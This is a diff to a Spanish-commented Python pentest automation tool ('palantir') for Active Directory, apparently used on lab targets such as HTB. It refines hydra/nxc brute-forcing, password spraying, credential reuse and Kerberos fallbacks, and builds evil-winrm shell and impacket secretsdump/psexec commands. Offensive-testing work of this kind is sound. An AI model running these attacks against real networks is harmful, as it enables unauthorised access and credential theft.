@@ -19303,13 +19518,14 @@ def _try_clock_sync(res, ip):
         # (NotBefore/NotAfter), no por la red. Aviso explícito en vez de dejarlo como un fallo de
         # red más — _http_get ya distingue error de red (None) de HTTP real, pero no esta causa.
         res["findings"].append(("info",
-            "Reloj local sincronizado automáticamente con el DC (ntpdate) — prerrequisito de Kerberos ya cubierto "
+            f"{_CLOCK_SYNCED_MARK} (ntpdate) — prerrequisito de Kerberos ya cubierto "
             "(aviso: si de aquí en adelante falla una petición HTTPS real como NVD/--cve, puede ser por "
             "validez de certificado tras este cambio de reloj, no por la red)"))
         return True
     res["next"].append(
         f"sudo ntpdate {ip}   # la sincronización automática falló (sin sudo cacheado o sin red NTP) — "
         "hazlo tú a mano ANTES de lo de abajo: Kerberos rechaza tickets si hay >5min de diferencia (MaxClockSkew por defecto)")
+    _suggest_faketime(res, ip)
     return False
 
 
@@ -22210,6 +22426,12 @@ def _hydra_bulk(res, np, ip, port, dp, bulk_users, bulk_passwords, no_bf, nxc, l
       · SMB normal: cada acierto de hydra se CONFIRMA con nxc (para saber si es admin -Pwn3d-
         y poder encadenar el volcado SAM/LSA; hydra no lo dice)."""
     import tempfile
+    if np == "smb" and nxc:
+        # hydra no dice que el servidor rechaza NTLM y deja un «0 válidas» falso; la cabecera de nxc sí
+        _rc, banner = run_capture([nxc, "smb", ip] + (["--port", str(port)] if port and dp and port != dp else []),
+                                  timeout=30, quiet=True)
+        if "(NTLM:False)" in (banner or ""):
+            return _nxc_bulk(res, np, ip, port, dp, bulk_users, bulk_passwords, no_bf, nxc, False, local_auth)
     hy = hydra_bin()
     service = _HYDRA_SERVICE[np]
     uf = tempfile.NamedTemporaryFile("w", delete=False, suffix=".users")
@@ -22261,6 +22483,7 @@ def _hydra_bulk(res, np, ip, port, dp, bulk_users, bulk_passwords, no_bf, nxc, l
             safe_out = _mask_out(safe_out, pw)
     hits = _parse_hydra_hits(out)
     conn_errors = any(s in out for s in ("too many connection errors", "all children were disabled",
+                                         "Too many connect errors", "disabled because of too many errors",
                                          "could not connect", "No route to host"))
     # SMB que mapea cualquier credencial a invitado (guest, `map to guest = Bad User`): hydra da
     # TODO por válido (falso positivo) → no distingue el login real. NO se omite: se reintenta con
@@ -22961,7 +23184,7 @@ def _reuse_chain(ip, buckets, proto_meta, res_by_proto, cred_pool, tried, enrich
                     # Mismo arreglo automático que provided_creds_check ("que palantir haga todo
                     # solo"): krb5.conf + reintento con '-k' sin tocar nada a mano; si no se puede
                     # arreglar, cae al next-step manual de siempre.
-                    _krb_ok, _krb_pwn, _krb_out, _krb_tried, _krb_skew = _kerberos_fallback(res, nxc, np, ip, u, secret, ch, domain, local_auth, dc_host=dc_host)
+                    _krb_ok, _krb_pwn, _krb_out, _krb_tried, _krb_skew = _kerberos_fallback(res, nxc, np, ip, u, secret, ch, domain, local_auth, dc_host=dc_host, port=port, dp=dp)
                     if _krb_ok or _krb_pwn:
                         ok, safe_out, use_krb = _krb_ok, _mask_out(_krb_out, secret), True
                         pwn = _krb_pwn
@@ -22986,7 +23209,7 @@ def _reuse_chain(ip, buckets, proto_meta, res_by_proto, cred_pool, tried, enrich
                             "NO la des por inválida: suele indicar NTLM restringido/deshabilitado en el DC ('Network "
                             "security: Restrict NTLM'), que solo acepta Kerberos (nxc negocia NTLM por defecto salvo "
                             "que se pida '-k')."))
-                        res["next"].append(_nxc_kerberos_retry_cmd(nxc, np, ip, u, secret, ch, domain))
+                        res["next"].append(_nxc_kerberos_retry_cmd(nxc, np, ip, u, secret, ch, domain, port, dp))
                 if not (ok or pwn) and _winrm_ntlm_only_indeterminate(np, safe_out):
                     # Mismo aviso que provided_creds_check (ver _winrm_ntlm_only_indeterminate):
                     # limitación del propio nxc (su módulo WinRM no habla Kerberos), no un rechazo
@@ -23099,6 +23322,7 @@ def provided_creds_check(ip, services, creds, bulk=None, local_auth=False, is_ha
     ESTA fase. Nunca fuerza bruta: son credenciales YA confirmadas, se reprueban con el MISMO
     1 intento por par/protocolo que el resto de _reuse_chain, y respetan --no-creds igual que
     cualquier otra entrada de la 5d (el llamante no pasa `extra_pool` si --no-creds está activo)."""
+    (_NOT_DC_IPS.add if _looks_member_server(services) else _NOT_DC_IPS.discard)(ip)
     import tempfile
     if not creds and not bulk and not extra_pool:
         return []
@@ -23407,7 +23631,7 @@ def provided_creds_check(ip, services, creds, bulk=None, local_auth=False, is_ha
                 # arreglar (sin dominio, krb5.conf ya tenía contenido y sin backup posible, sin
                 # sudo cacheado, el reintento con '-k' también falla…) cae al next-step manual de
                 # siempre (_nxc_kerberos_retry_cmd).
-                _krb_ok, _krb_pwn, _krb_out, _krb_tried, _krb_skew = _kerberos_fallback(res, nxc, np, ip, u, p, h, enum_dom, la, dc_host=dc_host)
+                _krb_ok, _krb_pwn, _krb_out, _krb_tried, _krb_skew = _kerberos_fallback(res, nxc, np, ip, u, p, h, enum_dom, la, dc_host=dc_host, port=port, dp=dp)
                 if _krb_ok or _krb_pwn:
                     ok, out, use_krb = _krb_ok, _krb_out, True
                     res.setdefault("_krb_ok", []).append((u, p, h, _krb_pwn, enum_dom))
@@ -23429,7 +23653,7 @@ def provided_creds_check(ip, services, creds, bulk=None, local_auth=False, is_ha
                         "NO la des por inválida: suele indicar NTLM restringido/deshabilitado en el DC ('Network "
                         "security: Restrict NTLM'), que solo acepta Kerberos (nxc negocia NTLM por defecto salvo "
                         "que se pida '-k')."))
-                    res["next"].append(_nxc_kerberos_retry_cmd(nxc, np, ip, u, p, h, enum_dom))
+                    res["next"].append(_nxc_kerberos_retry_cmd(nxc, np, ip, u, p, h, enum_dom, port, dp))
             if not ok and _winrm_ntlm_only_indeterminate(np, out):
                 # Limitación del propio nxc (no del DC, ver _winrm_ntlm_only_indeterminate): su
                 # módulo WinRM no sabe hablar Kerberos, así que esto falla SIEMPRE con nxc si el DC
@@ -26650,6 +26874,48 @@ def _has_port_scan(base):
     return bool(parsed and parsed["ports"])
 
 
+# Lo que un run deja en la carpeta y otro da por suyo (usuarios, hashes, botín). spray_history.json se queda:
+# es lo que avisa de que una contraseña ya se roció.
+_PER_RUN_LOOT = ("ad_users.txt", ".ad_users_nonad.txt", ".ad_users_kerbrute_parcial", "spray_users_pendientes.txt",
+                 "asrep_kerbrute.txt", "asrep.txt", "kerb.txt", "loot")
+
+
+def _archive_previous_loot(base, args):
+    """Sin --resume, lo del escaneo anterior (la IP puede ser ya otra máquina) se aparta a
+    <base>/anterior/<fecha>/: no se borra nada. Lo que el operador pasa en esta misma orden
+    (-U, -P, --creds-file…) no se mueve."""
+    given = []
+    for value in vars(args).values():
+        if isinstance(value, str) and value:
+            try:
+                path = Path(value).expanduser()
+                if path.exists():
+                    given.append(path.resolve())
+            except (OSError, ValueError):
+                continue
+    dest = base / "anterior" / time.strftime("%Y%m%d-%H%M%S")
+    moved = []
+    for name in _PER_RUN_LOOT:
+        item = base / name
+        if not item.exists():
+            continue
+        real = item.resolve()
+        if any(g == real or real in g.parents for g in given):
+            continue
+        try:
+            dest.mkdir(parents=True, exist_ok=True)
+            os.replace(item, dest / name)
+            moved.append(name)
+        except OSError as e:
+            warn(f"no pude apartar {item} del escaneo anterior: {e}")
+    if moved:
+        for folder in (dest.parent, dest):
+            ids = _real_user_ids()
+            if ids:
+                _chown_real(folder, ids)
+        info(f"Run sin --resume: aparto lo del escaneo anterior ({', '.join(moved)}) en {dest}")
+
+
 def _confirm_fresh_scan_overwrite(base, args):
     """Si `base` ya tiene un findings.json de un escaneo ANTERIOR y este run NO lleva --resume,
     ese escaneo está a punto de perderse: nmap reescribe sus XML (nmapdir) MUCHO antes de que se
@@ -27881,6 +28147,16 @@ def _drop_outdated_steps(footprints, auth, origins=None):
                 del cmd_for[key]
 
 
+# Scripts de impacket 0.13.1 que declaran -k. getTGT queda fuera (ya ES el paso Kerberos). En los demás
+# (ticketer, ticketConverter, getPac, rpcdump…) argparse toma -k como abreviatura de otra opción y aborta.
+_IMPACKET_K_TOOLS = frozenset(
+    "Get-GPPPassword GetADComputers GetADUsers GetLAPSPassword GetNPUsers GetUserSPNs addcomputer atexec "
+    "attrib badsuccessor checkMSSQLStatus dacledit dcomexec dpapi dpapidump filetime findDelegation getST "
+    "keylistattack lookupsid machine_role mssqlclient net netview owneredit psexec raiseChild rbcd reg "
+    "regsecrets sambaPipe samrdump secretsdump services smbclient smbexec tstool wmiexec wmipersist "
+    "wmiquery".lower().split())
+
+
 def _kerberos_step(step, users, fqdn, domain):
     """Adapta un next-step que usa una credencial de `users` a un DC sin NTLM: '-k' en las
     herramientas que lo admiten (con FQDN donde el SPN lo exige), getTGT + 'evil-winrm -r' para
@@ -27911,17 +28187,23 @@ def _kerberos_step(step, users, fqdn, domain):
             value = "".join(shlex.split(secret.group(2)))
         except ValueError:
             return step
+        # SSL y puerto del comando original (evil-winrm -S/-P, nxc --port): sin ellos va al 5985 en claro
+        ssl = tool == "evil-winrm" and bool(re.search(r"\s(?:-S|--ssl)(?=\s|$)", cmd))
+        pm = re.search(r"\s(?:-P|--port)[\s=]+(\d+)", cmd)
+        wport = int(pm.group(1)) if pm else 5985
+        ssl = ssl or wport == 5986
+        extra = (" -S" if ssl else "") + (f" -P {wport}" if wport not in (5985, 5986) else "")
         account = (f"{shlex.quote(f'{domain}/{user}')} -hashes :{shlex.quote(value)}" if secret.group(1) == "H"
                    else shlex.quote(f"{domain}/{user}:{value}"))
         return (f"impacket-getTGT {account} && KRB5CCNAME={shlex.quote(user + '.ccache')} "
-                f"evil-winrm -i {fqdn or ip} -r {domain.upper()}   # shell por WinRM con Kerberos (NTLM "
+                f"evil-winrm -i {fqdn or ip}{extra} -r {domain.upper()}   # shell por WinRM con Kerberos (NTLM "
                 "deshabilitado en el DC)" + (f"; si da KRB_AP_ERR_SKEW: sudo ntpdate {ip}" if ip else ""))
     if has_k:
         return step
     if tool in _NXC_BASENAMES:
         if proto in ("smb", "ldap", "wmi", "mssql", "rdp"):
             cmd = k_after_secret(cmd)
-    elif tool.startswith("impacket-") and tool != "impacket-getTGT":
+    elif tool.startswith("impacket-") and tool[len("impacket-"):].lower() in _IMPACKET_K_TOOLS:
         cmd = re.sub(r"(^|\s)(\S*impacket-[\w.\-]+)", r"\1\2 -k", cmd, count=1)
         if fqdn and ip and "@" + ip in cmd:                  # el SPN exige el nombre, no la IP
             cmd = cmd.replace("@" + ip, "@" + fqdn)
@@ -28708,6 +28990,7 @@ def run_one(ip, name, args, folder=None):
     # 57s). monotonic() no se ve afectado por ajustes del reloj de pared.
     _t0 = time.monotonic()   # para el tiempo total en el resumen final (print_run_summary)
     nmapdir, webdir = base / "nmap", base / "web"
+    previous_run = (base / "findings.json").is_file() or (base / "commands.log").is_file()
     if not base.parent.exists():
         _CREATED_OUTDIRS.add(base.parent)   # la creamos nosotros: bajo sudo se entrega (ver _own_outdir)
     nmapdir.mkdir(parents=True, exist_ok=True)
@@ -28715,6 +28998,8 @@ def run_one(ip, name, args, folder=None):
     chown_dirs(base)   # bajo sudo: carpetas al usuario real YA (poder borrar/leer aunque se interrumpa)
     _harden_results_dir(base)   # 0700: los informes llevan credenciales en claro
     _rotate_error_log(base)
+    if previous_run and not args.resume:
+        _archive_previous_loot(base, args)
     _set_commands_log(base / "commands.log")
     info(f"Resultados en {base}")
 
@@ -29161,7 +29446,8 @@ def run_one(ip, name, args, folder=None):
             footprints, whatweb_cache = footprint_services(ip, services, host, extra_dom, args.aggressive, webs_fp,
                                                             base=base, has_creds=bool(pcreds),
                                                             no_vhost_fuzz=args.no_vhost_fuzz,
-                                                            vhost_wordlist=args.vhost_wordlist, on_web=_web_ready)
+                                                            vhost_wordlist=args.vhost_wordlist, on_web=_web_ready,
+                                                            explicit_domain=getattr(args, "domain", None))
             for f in footprints:
                 f["phase"] = "footprint"
             if resume_reuse_ok:   # lo que falla ahora pero salió bien la otra vez se conserva
@@ -29327,7 +29613,8 @@ def run_one(ip, name, args, folder=None):
                 if _early_nxc_dom:
                     _early_domains = sorted(set(_early_domains) | {_early_nxc_dom}
                                             | ({f"{_early_nxc_name.lower()}.{_early_nxc_dom}"} if _early_nxc_name else set()))
-                _early_ad_domain = _pick_ad_domain(_early_domains, extra_dom, getattr(args, "domain", None))
+                _early_ad_domain = _pick_ad_domain(_early_domains, extra_dom, getattr(args, "domain", None),
+                                        declared=_declared_ad_domain(services, host))
                 # FQDN del objetivo ('netbios.dominio'), para que el looteo real de smbclient (ver
                 # _loot_share/provided_creds_check) y 'certipy find -k' construyan el SPN correcto
                 # por Kerberos — operator-reported en vivo (HTB Voleur: smbclient con la IP como
@@ -29391,6 +29678,8 @@ def run_one(ip, name, args, folder=None):
     # tiraba el informe ENTERO (terminal + HTML + MD + JSON) tras un run credencializado largo.
     try:
         _run_deferred_kerbrute_fallback(footprints)
+        if any(f.get("failed") and f.get("proto") == "kerberos" and f.get("phase") == "footprint" for f in footprints):
+            footprint_ok, footprint_partial = False, True   # userenum cortado: --resume lo repite
     except Exception as e:
         _phase_fail("kerbrute diferido (fallback)", e, base)
     # Metadata de escaneo (tipo efectivo, puertos 'flapping', Fase 2 truncada): se añade al final
@@ -29495,7 +29784,8 @@ def run_one(ip, name, args, folder=None):
         # discover_domains() corre aquí, después del footprint — con un placeholder literal
         # "DOMINIO" a rellenar a mano. Ya que lo sabemos, se lo rellena al informe (no a la
         # salida en vivo de arriba, ya impresa) en vez de dejar el placeholder para siempre.
-        ad_domain = _pick_ad_domain(domains, extra_dom, getattr(args, "domain", None))
+        ad_domain = _pick_ad_domain(domains, extra_dom, getattr(args, "domain", None),
+                                        declared=_declared_ad_domain(services, host))
         _fill_domain_placeholder(footprints, ad_domain)
     if not scans.serial:                     # si el hostname no resolvía antes, /etc/hosts ya puede tenerlo
         try:
@@ -29528,7 +29818,8 @@ def run_one(ip, name, args, folder=None):
     spray_fp, spray_hits = None, []
     if SPRAY_PASSWORDS:
         try:
-            ad_domain_for_spray = _pick_ad_domain(domains, extra_dom, getattr(args, "domain", None))
+            ad_domain_for_spray = _pick_ad_domain(domains, extra_dom, getattr(args, "domain", None),
+                                        declared=_declared_ad_domain(services, host))
             spray_fp, spray_hits = _spray_phase(ip, ad_domain_for_spray, base, services,
                                                 done=(prev_spray or {}).get("sprayed"))
             if spray_fp:
@@ -29565,6 +29856,9 @@ def run_one(ip, name, args, folder=None):
         if prev_spray:   # si trae lo de otra versión, sigue constando
             _spray_all["palantir_version"] = prev_spray.get("palantir_version", __version__)
         footprints.append(_spray_all)
+    # Después del spray (y de su retroalimentación): fp_kerberos, el reintento de credenciales y el
+    # propio spray pueden sincronizar el reloj cada uno — en el informe ese aviso va una sola vez.
+    _dedup_clock_finding(footprints)
     if spray_hits:   # lo que confirmó el spray también rellena los siguientes pasos
         _fill_cred_placeholder(footprints)
     _fill_ssh_key_steps(footprints, services, base)
@@ -30409,7 +30703,18 @@ def _build_argparser():
     return ap
 
 
+def _drop_inherited_ccache():
+    """palantir pasa siempre la credencial de forma explícita: con un KRB5CCNAME heredado de la terminal,
+    impacket y certipy usan ESE ticket (quizá de otro usuario) en vez de la credencial dada. Se quita del
+    entorno de todo lo que se lance; un env= propio de una llamada a run_capture sigue mandando."""
+    cc = os.environ.pop("KRB5CCNAME", None)
+    if cc:
+        warn(f"KRB5CCNAME apuntaba a {cc}: se ignora para las herramientas que lanza palantir (usan la "
+             "credencial que le des, no ese ticket).")
+
+
 def main():
+    _drop_inherited_ccache()
     ap = _build_argparser()
     _ABORT.clear()
     _WEB_ABORT.clear()
